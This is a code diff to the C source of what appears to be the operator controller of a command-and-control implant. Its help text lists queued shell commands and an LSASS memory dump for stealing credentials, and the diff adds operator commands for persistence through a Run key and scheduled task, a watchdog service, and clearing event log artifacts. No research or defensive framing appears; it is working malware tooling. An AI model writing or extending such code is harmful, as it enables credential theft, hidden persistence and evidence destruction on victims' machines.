@@ -429,6 +429,11 @@ static void print_help(void)
     printf("  Commands:\n");
     printf("    <cmd>              Queue shell command\n");
     printf("    creds              Trigger LSASS memory dump\n");
+    printf("    persist            Enable persistence (Run key + Task)\n");
+    printf("    unpersist          Remove persistence\n");
+    printf("    watchdog           Install watchdog service\n");
+    printf("    watchdog_stop      Uninstall watchdog service\n");
+    printf("    clean_logs         Clean event log artifacts\n");
     printf("    shell_stop         Stop the persistent shell\n");
     printf("    info               Get system info from agent\n");
     printf("    sessions           List active sessions\n");
@@ -552,6 +557,41 @@ int main(void)
                 } else {
                     printf("[controller] no active session\n");
                 }
+                continue;
+            }
+            if (strcmp(line, "persist") == 0) {
+                session_t *s = session_first_active();
+                int seq = s ? session_next_seq(s->id) : 1;
+                queue_command(CMD_PERSIST, "", seq);
+                printf("[controller] queued: persist (seq %d)\n", seq);
+                continue;
+            }
+            if (strcmp(line, "unpersist") == 0) {
+                session_t *s = session_first_active();
+                int seq = s ? session_next_seq(s->id) : 1;
+                queue_command(CMD_UNPERSIST, "", seq);
+                printf("[controller] queued: unpersist (seq %d)\n", seq);
+                continue;
+            }
+            if (strcmp(line, "watchdog") == 0) {
+                session_t *s = session_first_active();
+                int seq = s ? session_next_seq(s->id) : 1;
+                queue_command(CMD_WATCHDOG, "", seq);
+                printf("[controller] queued: watchdog install (seq %d)\n", seq);
+                continue;
+            }
+            if (strcmp(line, "watchdog_stop") == 0) {
+                session_t *s = session_first_active();
+                int seq = s ? session_next_seq(s->id) : 1;
+                queue_command(CMD_WATCHDOG_STOP, "", seq);
+                printf("[controller] queued: watchdog uninstall (seq %d)\n", seq);
+                continue;
+            }
+            if (strcmp(line, "clean_logs") == 0) {
+                session_t *s = session_first_active();
+                int seq = s ? session_next_seq(s->id) : 1;
+                queue_command(CMD_CLEAN_LOGS, "", seq);
+                printf("[controller] queued: clean_logs (seq %d)\n", seq);
                 continue;
             }
 
